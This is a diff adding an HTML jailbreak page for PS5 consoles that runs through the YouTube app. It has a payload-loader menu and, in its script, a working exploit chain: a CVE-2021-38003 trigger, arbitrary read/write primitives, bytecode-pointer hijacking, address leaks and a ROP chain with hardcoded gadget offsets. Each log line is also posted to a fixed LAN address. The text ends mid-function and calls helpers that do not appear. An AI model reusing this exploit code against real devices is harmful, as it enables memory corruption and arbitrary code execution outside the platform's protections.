@@ -1,0 +1,1478 @@
+<!--
+ * Copyright (C) 2025 Gezine
+ *
+ * This software may be modified and distributed under the terms
+ * of the MIT license.  See the LICENSE file for details.
+ * -->
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Y2JB - YouTube App Jailbreak</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        * {
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(135deg, #1a1a2e, #16213e);
+            color: #fff;
+            margin: 0;
+            padding: 0;
+            font-size: 16px;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .header {
+            background: rgba(0, 0, 0, 0.8);
+            padding: 1rem;
+            text-align: center;
+            border-bottom: 2px solid #00ff88;
+        }
+        
+        .header h1 {
+            margin: 0;
+            color: #00ff88;
+            font-size: 2rem;
+            text-shadow: 0 0 10px rgba(0, 255, 136, 0.5);
+        }
+        
+        .header p {
+            margin: 0.5rem 0 0 0;
+            color: #ccc;
+        }
+        
+        .main-content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            padding: 2rem;
+        }
+        
+        .view {
+            display: none;
+            flex: 1;
+        }
+        
+        .view.selected {
+            display: flex;
+            flex-direction: column;
+        }
+        
+        .pre-jb-view {
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+        }
+        
+        .btn {
+            display: inline-block;
+            padding: 1rem 2rem;
+            background: linear-gradient(45deg, #00ff88, #00cc6a);
+            color: #000;
+            text-decoration: none;
+            border-radius: 8px;
+            font-weight: bold;
+            font-size: 1.2rem;
+            margin: 0.5rem;
+            transition: all 0.3s ease;
+            border: none;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(0, 255, 136, 0.3);
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(0, 255, 136, 0.5);
+        }
+        
+        .btn:active {
+            transform: translateY(0);
+        }
+        
+        .btn.secondary {
+            background: linear-gradient(45deg, #666, #888);
+            color: #fff;
+            box-shadow: 0 4px 15px rgba(102, 102, 102, 0.3);
+        }
+        
+        .btn.secondary:hover {
+            box-shadow: 0 6px 20px rgba(102, 102, 102, 0.5);
+        }
+        
+        .console-view {
+            background: rgba(0, 0, 0, 0.6);
+            border-radius: 8px;
+            padding: 1rem;
+            margin: 1rem 0;
+        }
+        
+        .log {
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+            line-height: 1.4;
+            max-height: 400px;
+            overflow-y: auto;
+            background: rgba(0, 0, 0, 0.8);
+            padding: 1rem;
+            border-radius: 4px;
+            border: 1px solid #333;
+        }
+        
+        .log div {
+            margin: 0;
+            padding: 2px 0;
+        }
+        
+        .LOG-DEBUG { color: #888; }
+        .LOG-INFO { color: #00aaff; }
+        .LOG-LOG { color: #fff; }
+        .LOG-WARN { color: #ffaa00; }
+        .LOG-ERROR { color: #ff4444; }
+        .LOG-SUCCESS { color: #00ff88; }
+        
+        .payloads-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 1rem;
+            margin: 1rem 0;
+        }
+        
+        .payload-card {
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 8px;
+            padding: 1rem;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            transition: all 0.3s ease;
+        }
+        
+        .payload-card:hover {
+            background: rgba(255, 255, 255, 0.15);
+            border-color: #00ff88;
+            transform: translateY(-2px);
+        }
+        
+        .payload-title {
+            font-size: 1.2rem;
+            font-weight: bold;
+            color: #00ff88;
+            margin-bottom: 0.5rem;
+        }
+        
+        .payload-description {
+            color: #ccc;
+            margin-bottom: 0.5rem;
+            font-size: 0.9rem;
+        }
+        
+        .payload-meta {
+            font-size: 0.8rem;
+            color: #888;
+            margin-bottom: 1rem;
+        }
+        
+        .payload-btn {
+            width: 100%;
+            padding: 0.8rem;
+            background: linear-gradient(45deg, #00ff88, #00cc6a);
+            color: #000;
+            border: none;
+            border-radius: 4px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+        
+        .payload-btn:hover {
+            background: linear-gradient(45deg, #00cc6a, #00aa55);
+        }
+        
+        .payload-btn:disabled {
+            background: #666;
+            color: #999;
+            cursor: not-allowed;
+        }
+        
+        .toast-container {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            z-index: 1000;
+        }
+        
+        .toast {
+            background: rgba(0, 0, 0, 0.9);
+            color: #fff;
+            padding: 1rem;
+            border-radius: 8px;
+            margin-bottom: 0.5rem;
+            border-left: 4px solid #00ff88;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.5);
+            animation: slideIn 0.3s ease;
+        }
+        
+        .toast.error {
+            border-left-color: #ff4444;
+        }
+        
+        .toast.warning {
+            border-left-color: #ffaa00;
+        }
+        
+        @keyframes slideIn {
+            from {
+                transform: translateX(100%);
+                opacity: 0;
+            }
+            to {
+                transform: translateX(0);
+                opacity: 1;
+            }
+        }
+        
+        .footer {
+            background: rgba(0, 0, 0, 0.8);
+            padding: 1rem;
+            text-align: center;
+            border-top: 1px solid #333;
+            color: #888;
+            font-size: 0.9rem;
+        }
+        
+        .status-bar {
+            background: rgba(0, 0, 0, 0.6);
+            padding: 0.5rem 1rem;
+            border-bottom: 1px solid #333;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .status-item {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+        }
+        
+        .status-indicator {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #ff4444;
+        }
+        
+        .status-indicator.active {
+            background: #00ff88;
+            box-shadow: 0 0 10px rgba(0, 255, 136, 0.5);
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #333;
+            border-radius: 50%;
+            border-top-color: #00ff88;
+            animation: spin 1s ease-in-out infinite;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <div class="header">
+        <h1>Y2JB - YouTube App Jailbreak</h1>
+        <p>Userland Code Execution for PS5 Firmware 1.00-12.00</p>
+    </div>
+    
+    <!-- Status Bar -->
+    <div class="status-bar">
+        <div class="status-item">
+            <div class="status-indicator" id="exploit-status"></div>
+            <span>Exploit Status</span>
+        </div>
+        <div class="status-item">
+            <div class="status-indicator" id="elf-loader-status"></div>
+            <span>ELF Loader</span>
+        </div>
+        <div class="status-item">
+            <span id="current-fw">Firmware: Loading...</span>
+        </div>
+    </div>
+    
+    <!-- Main Content -->
+    <div class="main-content">
+        <!-- Pre-Jailbreak View -->
+        <div id="pre-jb-view" class="view selected">
+            <div class="pre-jb-view">
+                <h2>Ready for Jailbreak</h2>
+                <p>Click "Start Y2JB" to begin the exploit</p>
+                <button class="btn" id="run-jb" onclick="startExploit()">Start Y2JB</button>
+                <button class="btn secondary" id="run-wk-only" onclick="startExploit(true)">Webkit-only (Sender)</button>
+            </div>
+        </div>
+        
+        <!-- Console View -->
+        <div id="console-view" class="view">
+            <div class="console-view">
+                <h3>Exploit Log</h3>
+                <div id="console" class="log"></div>
+            </div>
+        </div>
+        
+        <!-- Payloads View -->
+        <div id="payloads-view" class="view">
+            <h2>Payloads</h2>
+            <div id="payloads-grid" class="payloads-grid">
+                <!-- Payloads will be loaded dynamically here -->
+            </div>
+        </div>
+    </div>
+    
+    <!-- Toast Container -->
+    <div id="toast-container" class="toast-container"></div>
+    
+    <!-- Footer -->
+    <div class="footer">
+        <p>Y2JB v1.0 - Credits: Gezine, umtx2 Team, etaHEN Team</p>
+        <p>Use at your own risk - For research purposes only</p>
+    </div>
+    
+    <script>
+        // Y2JB - YouTube App Jailbreak
+        // Vollständige Userland Code Execution mit Payload-Management
+        
+        const version_string = "Y2JB v1.0";
+        const supportedFirmwares = ["1.00", "1.01", "1.02", "1.05", "1.10", "1.11", "1.12", "1.13", "1.14", "2.00", "2.20", "2.25", "2.26", "2.30", "2.50", "2.70", "3.00", "3.10", "3.20", "3.21", "4.00", "4.02", "4.03", "4.50", "4.51", "5.00", "5.02", "5.10", "5.50", "6.00", "6.20", "6.50", "7.00", "7.01", "7.02", "7.40", "7.50", "7.60", "7.61", "8.00", "8.20", "8.40", "8.50", "8.60", "9.00", "9.03", "9.04", "9.50", "9.60", "10.00", "10.01", "10.50", "11.00", "11.02", "11.50", "12.00"];
+        
+        // Firmware Detection
+        const fw_idx = navigator.userAgent.indexOf('PlayStation; PlayStation 5/') + 27;
+        const fw_str = navigator.userAgent.substring(fw_idx, fw_idx + 4);
+        const fw_float = parseFloat(fw_str);
+        
+        // Global State
+        let outputElement = null;
+        let maxLines = 56;
+        let exploitRunning = false;
+        let elfLoaderRunning = false;
+        let currentPort = 0;
+        let payloadQueue = [];
+        
+        // Log Levels
+        const LogLevel = {
+            DEBUG: 0,
+            INFO: 1,
+            LOG: 2,
+            WARN: 3,
+            ERROR: 4,
+            SUCCESS: 5,
+            FLAG_TEMP: 0x1000
+        };
+        
+        let lastLogIsTemp = false;
+        
+        // GUI Functions
+        function switchView(viewId) {
+            document.querySelectorAll('.view').forEach(view => {
+                view.classList.remove('selected');
+            });
+            document.getElementById(viewId).classList.add('selected');
+        }
+        
+        function updateStatusIndicator(id, active) {
+            const indicator = document.getElementById(id);
+            if (active) {
+                indicator.classList.add('active');
+            } else {
+                indicator.classList.remove('active');
+            }
+        }
+        
+        function showToast(message, type = 'info', duration = 5000) {
+            const container = document.getElementById('toast-container');
+            const toast = document.createElement('div');
+            toast.className = `toast ${type}`;
+            toast.textContent = message;
+            
+            container.appendChild(toast);
+            
+            if (duration > 0) {
+                setTimeout(() => {
+                    if (toast.parentNode) {
+                        toast.parentNode.removeChild(toast);
+                    }
+                }, duration);
+            }
+            
+            return toast;
+        }
+        
+        function updateToastMessage(toast, message) {
+            if (toast && toast.parentNode) {
+                toast.textContent = message;
+            }
+        }
+        
+        function removeToast(toast) {
+            if (toast && toast.parentNode) {
+                toast.parentNode.removeChild(toast);
+            }
+        }
+        
+        // Enhanced Logging System
+        async function log(message, level = LogLevel.LOG) {
+            if (!outputElement) {
+                outputElement = document.getElementById('console');
+                if (!outputElement) {
+                    outputElement = document.createElement('div');
+                    outputElement.id = 'console';
+                    outputElement.className = 'log';
+                    document.body.appendChild(outputElement);
+                }
+            }
+            
+            const isTemp = level & LogLevel.FLAG_TEMP;
+            level = level & ~LogLevel.FLAG_TEMP;
+            const elemClass = ["LOG-DEBUG", "LOG-INFO", "LOG-LOG", "LOG-WARN", "LOG-ERROR", "LOG-SUCCESS"][level];
+            
+            if (isTemp && lastLogIsTemp) {
+                const lastChild = outputElement.lastChild;
+                if (lastChild) {
+                    lastChild.innerText = message;
+                    lastChild.className = elemClass;
+                }
+                return;
+            } else if (isTemp) {
+                lastLogIsTemp = true;
+            } else {
+                lastLogIsTemp = false;
+            }
+            
+            let logElem = document.createElement("div");
+            logElem.innerText = message;
+            logElem.className = elemClass;
+            outputElement.appendChild(logElem);
+            
+            if (outputElement.children.length > maxLines) {
+                outputElement.removeChild(outputElement.children[0]);
+            }
+            
+            outputElement.scrollTop = outputElement.scrollHeight;
+            
+            await new Promise(resolve => requestAnimationFrame(resolve));
+    
+            try {
+                await fetch('http://192.168.1.180:8080/log', {
+                    method: 'POST',
+                    body: message,
+                });
+            } catch (e) { }
+        }
+        
+        function toHex(num) {
+            return '0x' + BigInt(num).toString(16).padStart(16, '0');
+        }
+        
+        // Payload System
+        const CUSTOM_ACTION_APPCACHE_REMOVE = "appcache-remove";
+        
+        const payload_map = [
+            {
+                displayTitle: "etaHEN",
+                description: "AIO HEN - All-in-One Homebrew Enabler",
+                fileName: "etaHEN-2.3B.bin",
+                author: "LightningMods, Buzzer, sleirsgoevy, ChendoChap, astrelsky, illusion, CTN, SiSTR0, Nomadic",
+                projectSource: "https://github.com/etaHEN/etaHEN",
+                binarySource: "https://github.com/etaHEN/etaHEN/blob/b41b22d7686bde5741f5b5e6b72076fc0f4cec56/etaHEN-2.3B.bin",
+                version: "2.3b",
+                toPort: 9021
+            },
+            {
+                displayTitle: "ps5-kstuff",
+                description: "FPKG enabler für PS5",
+                fileName: "kstuff.elf",
+                author: "sleirsgoevy, john-tornblom, EchoStretch, buzzer-re, idlesauce, BestPig, LightningMods, zecoxao",
+                projectSource: "https://github.com/EchoStretch/ps4jb-payloads/",
+                binarySource: "https://github.com/EchoStretch/ps4jb-payloads/actions/runs/17254240982",
+                version: "1.5",
+                supportedFirmwares: ["3.", "4.", "5."],
+                toPort: 9021
+            },
+            {
+                displayTitle: "Byepervisor HEN",
+                description: "FPKG enabler für ältere Firmwares",
+                fileName: "byepervisor.elf",
+                author: "SpecterDev, ChendoChap, flatz, fail0verflow, Znullptr, kiwidog, sleirsgoevy, EchoStretch, LightningMods, BestPig, zecoxao",
+                projectSource: "https://github.com/EchoStretch/Byepervisor",
+                binarySource: "https://github.com/EchoStretch/Byepervisor/actions/runs/14004003762",
+                version: "84164bb",
+                supportedFirmwares: ["1.00", "1.01", "1.02", "1.12", "1.14", "2.00", "2.20", "2.25", "2.26", "2.30", "2.50", "2.70"],
+                toPort: 9021
+            },
+            {
+                displayTitle: "websrv",
+                description: "Custom homebrew loader. Runs on port 8080.",
+                fileName: "websrv.elf",
+                author: "john-tornblom",
+                projectSource: "https://github.com/ps5-payload-dev/websrv",
+                binarySource: "https://github.com/ps5-payload-dev/websrv/releases/download/v0.23.1/Payload.zip",
+                version: "0.23.1",
+                toPort: 9021
+            },
+            {
+                displayTitle: "ftpsrv",
+                description: "FTP server. Runs on port 2121.",
+                fileName: "ftpsrv.elf",
+                author: "john-tornblom",
+                projectSource: "https://github.com/ps5-payload-dev/ftpsrv",
+                binarySource: "https://github.com/ps5-payload-dev/pacbrew-repo/actions/runs/14959644200",
+                version: "0.11.3",
+                toPort: 9021
+            },
+            {
+                displayTitle: "klogsrv",
+                description: "Klog server. Runs on port 3232.",
+                fileName: "klogsrv.elf",
+                author: "john-tornblom",
+                projectSource: "https://github.com/ps5-payload-dev/klogsrv",
+                binarySource: "https://github.com/ps5-payload-dev/pacbrew-repo/actions/runs/14959644200",
+                version: "0.5.3",
+                toPort: 9021
+            },
+            {
+                displayTitle: "shsrv",
+                description: "Telnet shell server. Runs on port 2323.",
+                fileName: "shsrv.elf",
+                author: "john-tornblom",
+                projectSource: "https://github.com/ps5-payload-dev/shsrv",
+                binarySource: "https://github.com/ps5-payload-dev/pacbrew-repo/actions/runs/14959644200",
+                version: "0.15",
+                toPort: 9021
+            },
+            {
+                displayTitle: "gdbsrv",
+                description: "GDB server. Runs on port 2159.",
+                fileName: "gdbsrv.elf",
+                author: "john-tornblom",
+                projectSource: "https://github.com/ps5-payload-dev/gdbsrv",
+                binarySource: "https://github.com/ps5-payload-dev/pacbrew-repo/actions/runs/14959644200",
+                version: "0.5",
+                toPort: 9021
+            },
+            {
+                displayTitle: "ps5debug",
+                description: "Debugger",
+                fileName: "ps5debug_v1.0b5.elf",
+                author: "SiSTR0, ctn123",
+                projectSource: "https://github.com/GoldHEN/ps5debug",
+                binarySource: "https://github.com/GoldHEN/ps5debug/releases/download/1.0b5/ps5debug_v1.0b5.elf",
+                version: "1.0b5",
+                supportedFirmwares: ["3.", "4.", "5."],
+                toPort: 9021
+            },
+            {
+                displayTitle: "kstuff-toggle",
+                description: "Kstuff Toggle Beta",
+                fileName: "kstuff-toggle.elf",
+                author: "EchoStretch, john-tornblom",
+                projectSource: "https://github.com/EchoStretch/kstuff-toggle",
+                binarySource: "https://github.com/EchoStretch/kstuff-toggle/actions/runs/15086245462",
+                version: "0.2",
+                supportedFirmwares: ["3.", "4.", "5."],
+                toPort: 9021
+            },
+            {
+                displayTitle: "ps5-versions",
+                description: "Shows kernel build, os and sdk versions",
+                fileName: "ps5-versions.elf",
+                author: "SiSTRo",
+                projectSource: "https://github.com/SiSTR0/ps5-versions",
+                binarySource: "https://github.com/SiSTR0/ps5-versions/releases/download/v1.0/ps5-versions.elf",
+                version: "1.0",
+                supportedFirmwares: ["1.", "2.", "3.", "4."]
+            },
+            {
+                displayTitle: "ps5-remoteplay-get-pin",
+                description: "Get Remote Play PIN for offline activated users. Send again to cancel.",
+                fileName: "rp-get-pin.elf",
+                author: "idlesauce",
+                projectSource: "https://github.com/idlesauce/ps5-remoteplay-get-pin",
+                binarySource: "https://github.com/idlesauce/ps5-remoteplay-get-pin/releases/tag/v0.1.1",
+                version: "0.1.1",
+                toPort: 9021
+            },
+            {
+                displayTitle: "libhijacker game-patch",
+                description: "Patches supported games to run at higher framerates, and adds debug menus to certain titles.",
+                fileName: "libhijacker-game-patch.v1.160.elf",
+                author: "illusion0001, astrelsky",
+                projectSource: "https://github.com/illusion0001/libhijacker",
+                binarySource: "https://github.com/illusion0001/libhijacker-game-patch/releases/tag/1.160-75ab26a3",
+                version: "1.160",
+                supportedFirmwares: ["3.", "4."]
+            },
+            {
+                displayTitle: "Browser appcache remover",
+                description: "Deletes browser cache for current user",
+                fileName: "",
+                author: "Storm21CH, idlesauce",
+                projectSource: "",
+                binarySource: "",
+                version: "1.0",
+                customAction: CUSTOM_ACTION_APPCACHE_REMOVE
+            }
+        ];
+        
+        function isPayloadSupported(payload) {
+            if (!payload.supportedFirmwares) {
+                return true;
+            }
+            
+            return payload.supportedFirmwares.some(fw => {
+                if (fw.endsWith('.')) {
+                    return fw_str.startsWith(fw);
+                }
+                return fw_str === fw;
+            });
+        }
+        
+        function populatePayloadsPage(wkOnly = false) {
+            const grid = document.getElementById('payloads-grid');
+            grid.innerHTML = '';
+            
+            const supportedPayloads = payload_map.filter(payload => isPayloadSupported(payload));
+            
+            supportedPayloads.forEach(payload => {
+                if (wkOnly && !payload.toPort) {
+                    return; // Skip payloads that don't support webkit-only mode
+                }
+                
+                const card = document.createElement('div');
+                card.className = 'payload-card';
+                
+                card.innerHTML = `
+                    <div class="payload-title">${payload.displayTitle}</div>
+                    <div class="payload-description">${payload.description}</div>
+                    <div class="payload-meta">
+                        Version: ${payload.version} | Author: ${payload.author}
+                    </div>
+                    <button class="payload-btn" onclick="loadPayload('${payload.displayTitle}')">
+                        ${payload.toPort ? `Send to Port ${payload.toPort}` : 'Load Payload'}
+                    </button>
+                `;
+                
+                grid.appendChild(card);
+            });
+        }
+        
+        function loadPayload(payloadTitle) {
+            const payload = payload_map.find(p => p.displayTitle === payloadTitle);
+            if (!payload) {
+                showToast('Payload nicht gefunden!', 'error');
+                return;
+            }
+            
+            if (!isPayloadSupported(payload)) {
+                showToast(`Payload ${payloadTitle} wird auf Firmware ${fw_str} nicht unterstützt!`, 'error');
+                return;
+            }
+            
+            const toast = showToast(`${payload.displayTitle}: Wird geladen...`, 'info', -1);
+            payloadQueue.push({ payload, toast });
+        }
+        
+        // Main Exploit Functions
+        function startExploit(wkOnly = false) {
+            if (exploitRunning) {
+                showToast('Exploit is already running!', 'warning');
+                return;
+            }
+            
+            // Check firmware support
+            if (!supportedFirmwares.includes(fw_str)) {
+                showToast(`Firmware ${fw_str} is not supported!`, 'error');
+                return;
+            }
+            
+            exploitRunning = true;
+            updateStatusIndicator('exploit-status', true);
+            switchView('console-view');
+            
+            showToast('Y2JB Exploit starting...', 'info');
+            
+            // Start the main exploit
+            setTimeout(() => {
+                runMainExploit(wkOnly);
+            }, 1000);
+        }
+        
+        async function runMainExploit(wkOnly = false) {
+            try {
+                await log('=== Y2JB - YouTube App Jailbreak ===', LogLevel.INFO);
+                await log(`Firmware: ${fw_str}`, LogLevel.INFO);
+                await log(`Mode: ${wkOnly ? 'Webkit-only (Sender)' : 'Full Exploit'}`, LogLevel.INFO);
+                
+                // Run the original exploit code
+                await runOriginalExploit(wkOnly);
+                
+            } catch (error) {
+                await log(`EXCEPTION: ${error.message}`, LogLevel.ERROR);
+                await log(error.stack, LogLevel.ERROR);
+                showToast('Exploit failed!', 'error');
+                exploitRunning = false;
+                updateStatusIndicator('exploit-status', false);
+            }
+        }
+        
+        async function runOriginalExploit(wkOnly = false) {
+            await log('Starting Exploit...', LogLevel.INFO);
+            
+            // CVE-2021-38003
+            // https://starlabs.sg/blog/2022/12/the-hole-new-world-how-a-small-leak-will-sink-a-great-browser-cve-2021-38003/
+            let hole = trigger();
+            await log('CVE-2021-38003 triggered', LogLevel.SUCCESS);
+            
+            for (let i = 0; i < 0x10; i++) {
+                map1 = new Map();
+                map1.set(1, 1);
+                map1.set(hole, 1);
+                map1.delete(hole);
+                map1.delete(hole);
+                map1.delete(1);
+                oob_arr = new BigUint64Array([0x4141414141414141n]);
+            }
+            
+            victim_arr = new BigUint64Array([0x4343434343434343n, 0x4343434343434343n]);
+            obj_arr = [{}, {}];
+
+            map1.set(0x1e, -1);
+            gc();
+            map1.set(0x0, 0x1);
+            
+            const oob_arr_before = [];
+            for (let i = 0; i < 100; i++) {
+                oob_arr_before[i] = oob_arr[i];
+            }
+            
+            obj_arr[0] = 0x1n;
+
+            let obj_arr_offset = -1;
+            for (let i = 0; i < 100; i++) {
+                if (oob_arr[i] !== oob_arr_before[i]) {
+                    obj_arr_offset = i;
+                    break;
+                }
+            }
+            
+            await log('obj_arr_offset : ' + obj_arr_offset, LogLevel.INFO);
+            
+            const obj_arr_org_value = oob_arr[obj_arr_offset];
+            const victim_arr_org_base = oob_arr[33];
+            
+            function addrof(obj) {
+                obj_arr[0] = obj;
+                const addr = oob_arr[obj_arr_offset] - 1n;
+                oob_arr[obj_arr_offset] = obj_arr_org_value;
+                return addr;
+            }
+            
+            function read64(addr) {
+                oob_arr[33] = addr - 0xfn;
+                const value = victim_arr[0];
+                oob_arr[33] = victim_arr_org_base;
+                return value;
+            }
+            
+            function write64(addr, value) {
+                oob_arr[33] = addr - 0xfn;
+                victim_arr[0] = value;
+                oob_arr[33] = victim_arr_org_base;
+            }
+
+            function read8(addr) {
+                const qword = read64(addr & ~7n);
+                const byte_offset = Number(addr & 7n);
+                return (qword >> BigInt(byte_offset * 8)) & 0xFFn;
+            }
+
+            function write8(addr, value) {
+                const qword = read64(addr & ~7n);
+                const byte_offset = Number(addr & 7n);
+                const mask = 0xFFn << BigInt(byte_offset * 8);
+                const new_qword = (qword & ~mask) | ((BigInt(value) & 0xFFn) << BigInt(byte_offset * 8));
+                write64(addr & ~7n, new_qword);
+            }
+
+            function read16(addr) {
+                const qword = read64(addr & ~7n);
+                const byte_offset = Number(addr & 7n);
+                return (qword >> BigInt(byte_offset * 8)) & 0xFFFFn;
+            }
+            
+            function write16(addr, value) {
+                const qword = read64(addr & ~7n);
+                const byte_offset = Number(addr & 7n);
+                const mask = 0xFFFFn << BigInt(byte_offset * 8);
+                const new_qword = (qword & ~mask) | ((BigInt(value) & 0xFFFFn) << BigInt(byte_offset * 8));
+                write64(addr & ~7n, new_qword);
+            }
+            
+            function read32(addr) {
+                const qword = read64(addr & ~7n);
+                const byte_offset = Number(addr & 7n);
+                return (qword >> BigInt(byte_offset * 8)) & 0xFFFFFFFFn;
+            }
+
+            function write32(addr, value) {
+                const qword = read64(addr & ~7n);
+                const byte_offset = Number(addr & 7n);
+                const mask = 0xFFFFFFFFn << BigInt(byte_offset * 8);
+                const new_qword = (qword & ~mask) | ((BigInt(value) & 0xFFFFFFFFn) << BigInt(byte_offset * 8));
+                write64(addr & ~7n, new_qword);
+            }
+            
+            function get_backing_store(typed_array) {
+                const obj_addr = addrof(typed_array);
+                const external = read64(obj_addr + 0x38n);
+                const base = read64(obj_addr + 0x40n);
+                return base + external;
+            }
+            
+            const allocated_buffers = [];
+            
+            function malloc(size) {
+                const buffer = new ArrayBuffer(size);
+                const buffer_addr = addrof(buffer);
+                const backing_store = read64(buffer_addr + 0x20n);
+                allocated_buffers.push(buffer);
+                return backing_store;
+            }
+            
+            function write_string(addr, str) {
+                const encoder = new TextEncoder();
+                const bytes = encoder.encode(str);
+                
+                for (let i = 0; i < bytes.length; i++) {
+                    write8(addr + BigInt(i), bytes[i]);
+                }
+                
+                write8(addr + BigInt(bytes.length), 0);
+            }
+            
+            function alloc_string(str) {
+                const encoder = new TextEncoder();
+                const bytes = encoder.encode(str);
+                const addr = malloc(bytes.length + 1);
+                
+                for (let i = 0; i < bytes.length; i++) {
+                    write8(addr + BigInt(i), bytes[i]);
+                }
+                
+                write8(addr + BigInt(bytes.length), 0);
+                
+                return addr;
+            }
+            
+            await log('Memory primitives established', LogLevel.SUCCESS);
+            
+            // https://github.com/google/google-ctf/tree/main/2023/quals/sandbox-v8box/solution
+            // We don't have pointer compression
+            
+            function pwn(x) {
+                return x;
+            }
+            
+            pwn(1); // Generate bytecode
+            
+            await log("=== Bytecode Hijacking ===", LogLevel.INFO);
+            
+            const pwn_addr = addrof(pwn);
+            await log("JSFunction pwn @ " + toHex(pwn_addr), LogLevel.INFO);
+            
+            const sfi_addr = read64(pwn_addr + 0x18n) - 1n;
+            await log("SharedFunctionInfo @ " + toHex(sfi_addr), LogLevel.INFO);
+            
+            const bytecode_addr = read64(sfi_addr + 0x8n) - 1n;
+            await log("BytecodeArray @ " + toHex(bytecode_addr), LogLevel.INFO);
+            
+            const fake_bytecode_backing = malloc(0x2000);
+            await log("Fake bytecode backing store @ " + toHex(fake_bytecode_backing), LogLevel.INFO);
+            
+            // Copy original bytecode
+            for (let i = 0n; i < 0x200n; i += 8n) {
+                write64(fake_bytecode_backing + i, read64(bytecode_addr + i));
+            }
+
+            // Hijack bytecode pointer
+            write64(sfi_addr + 0x8n, fake_bytecode_backing + 1n);
+            await log("Bytecode pointer hijacked!", LogLevel.SUCCESS);
+            
+            // Write custom bytecode at offset 0x36
+            const bc_start = fake_bytecode_backing + 0x36n;
+            write8(bc_start, 0x25);      // Ldar
+            write8(bc_start + 1n, 0x0);
+            write8(bc_start + 2n, 0xAB); // Return
+            
+            const stack_addr = addrof(pwn(1)) + 0x1n;
+            await log("Stack leak @ " + toHex(stack_addr), LogLevel.INFO);
+            
+            const eboot_base = read64(stack_addr + 0x8n) - 0xFBC81Fn;
+            await log("eboot_base @ " + toHex(eboot_base), LogLevel.INFO);
+            
+            const libc_base = read64(eboot_base + 0x2A66660n) - 0x851A0n;
+            await log("libc_base @ " + toHex(libc_base), LogLevel.INFO);
+            
+            await log("=== Setting up ROP ===", LogLevel.INFO);
+            
+            // ROP chain buffer
+            const rop_chain = new BigUint64Array(0x1000);
+            const rop_chain_addr = get_backing_store(rop_chain);
+            await log("ROP chain @ " + toHex(rop_chain_addr), LogLevel.INFO);
+            
+            // Fake bytecode for r14 register
+            const fake_bc = new Uint8Array(64);
+            fake_bc[0] = 0xAB; // Return opcode - keeps interpreter happy
+            const fake_bc_addr = get_backing_store(fake_bc);
+            await log("Fake bytecode @ " + toHex(fake_bc_addr), LogLevel.INFO);
+            
+            // Fake frame - used to pivot stack and control registers
+            const fake_frame = new BigUint64Array(8);
+            const fake_frame_addr = addrof(fake_frame);
+            const fake_frame_backing = get_backing_store(fake_frame);
+            await log("Fake frame object @ " + toHex(fake_frame_addr), LogLevel.INFO);
+            await log("Fake frame backing @ " + toHex(fake_frame_backing), LogLevel.INFO);
+            
+            // Write r14 value to backing store
+            write64(fake_frame_backing + 0x21n, fake_bc_addr);
+            
+            // Pivot gadget
+            write64(fake_frame_addr + 0x09n, eboot_base + 0x49f7fn); // pop rsp ; ret
+            write64(fake_frame_addr + 0x11n, rop_chain_addr);
+            
+            const return_value_buf = new BigUint64Array(1);
+            const return_value_addr = get_backing_store(return_value_buf);
+            await log("return_value_addr @ " + toHex(return_value_addr), LogLevel.INFO);
+            
+            let saved_fp = 0x0n;
+
+            function call_rop(address, rax = 0x0n, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
+                let rop_i = 0;
+                
+                rop_chain[rop_i++] = eboot_base + 0x2d954n;  // pop rax ; ret
+                rop_chain[rop_i++] = rax;
+                
+                // Setup arguments
+                rop_chain[rop_i++] = eboot_base + 0xb0ec5n;  // pop rdi ; ret
+                rop_chain[rop_i++] = arg1;
+                rop_chain[rop_i++] = eboot_base + 0xb8a81n;  // pop rsi ; ret
+                rop_chain[rop_i++] = arg2;
+                rop_chain[rop_i++] = eboot_base + 0xb692n;   // pop rdx ; ret
+                rop_chain[rop_i++] = arg3;
+                rop_chain[rop_i++] = eboot_base + 0x187da3n; // pop rcx ; ret
+                rop_chain[rop_i++] = arg4;
+                rop_chain[rop_i++] = eboot_base + 0x1a8ff9n; // pop r8 ; ret
+                rop_chain[rop_i++] = arg5;
+                rop_chain[rop_i++] = eboot_base + 0x1394e01n; // pop r9 ; ret
+                rop_chain[rop_i++] = arg6;
+                
+                // Call function
+                rop_chain[rop_i++] = address;
+                
+                // Store rax to return_value_addr
+                rop_chain[rop_i++] = eboot_base + 0xb0ec5n;     // pop rdi ; ret
+                rop_chain[rop_i++] = return_value_addr;
+                rop_chain[rop_i++] = eboot_base + 0x49a77n;     // mov qword [rdi], rax ; ret
+    
+                // Return safe tagged value to JavaScript
+                rop_chain[rop_i++] = eboot_base + 0x1283d40n;   // mov rax, 0x200000000 ; ret
+    
+                rop_chain[rop_i++] = eboot_base + 0x69n; // pop rbp ; ret ;
+                rop_chain[rop_i++] = saved_fp;
+                
+                rop_chain[rop_i++] = eboot_base + 0xb1424n; // mov rsp, rbp ; pop rbp ; ret
+                
+                return pwn(fake_frame);
+            }
+            
+            function call(address, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
+                // Step 1: Set bytecode to leak frame pointer
+                write64(bc_start, 0xAB0025n);
